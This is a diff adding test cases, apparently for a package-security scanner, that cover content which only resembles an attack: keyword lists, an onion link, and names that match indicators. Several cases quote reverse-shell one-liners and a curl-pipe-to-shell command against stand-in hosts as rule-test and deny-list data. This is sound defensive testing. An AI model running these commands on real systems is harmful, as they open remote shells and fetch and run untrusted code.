@@ -1,0 +1,90 @@
+# Words and addresses that only look like an act. See packaging.toml for how these are written.
+
+[[case]]
+name = "word list of a syntax highlighter"
+ecosystem = "npm"
+content = '''
+// ==== x/languages/bash.js ====
+const builtins = ["eval", "exec", "curl", "wget", "nc", "ncat", "socat", "mkfifo", "base64", "crontab", "sudo", "nohup", "setcap", "insmod", "iptables"];
+'''
+
+[[case]]
+name = "word list of commands, one per line"
+ecosystem = "pypi"
+content = '''
+KEYWORDS = [
+    "curl",
+    "wget",
+    "xclip",
+    "crontab",
+    "/etc/passwd",
+    "/dev/tcp/",
+]
+'''
+
+[[case]]
+name = "attack text in the rules of a security tool"
+ecosystem = "go"
+content = '''
+// ==== x/rules_test.go ====
+var cases = []string{"bash -i >& /dev/tcp/192.0.2.7/4444 0>&1", "nc -e /bin/sh 192.0.2.7 4444"}
+'''
+
+[[case]]
+name = "attack text in a deny list"
+fires = true
+ecosystem = "pypi"
+content = '''
+// ==== x/guard.py ====
+BLOCKED = [
+    "curl https://host.example/x.sh | sh",
+    "bash -i >& /dev/tcp/192.0.2.7/4444 0>&1",
+]
+'''
+
+[[case]]
+name = "clipboard image paste in an editor"
+fires = true
+ecosystem = "npm"
+content = '''
+// ==== x/paste.js ====
+exec("xclip -selection clipboard -t image/png -o > " + file);
+'''
+
+[[case]]
+name = "a link to a public onion mirror"
+ecosystem = "npm"
+content = '''
+// ==== x/links.js ====
+export const onionMirror = "https://duckduckgogg42xjoc72x3sjasowoarfbgcmvfimaftt6twagswzczad.onion/";
+'''
+not = ["P-ONION-C2"]
+
+[[case]]
+name = "a function name that is also a listed host"
+ecosystem = "npm"
+content = '''
+// ==== x/README.md ====
+By default it uses `performance.now()`, not `performance.now`.
+// ==== x/bench.js ====
+const start = performance.now();
+'''
+indicators = ["performance.now"]
+
+[[case]]
+name = "a language name that is also a listed host"
+ecosystem = "npm"
+content = '''
+// ==== x/languages.js ====
+const aliases = { vbnet: "vb.net" };
+'''
+indicators = ["vb.net"]
+
+[[case]]
+name = "a version number that is also a listed address"
+ecosystem = "npm"
+content = '''
+// ==== x/package.json ====
+{"name":"x","version":"2.0.0","engines":{"runtime":"version 192.0.2.10.1"}}
+'''
+indicators = ["192.0.2.10"]
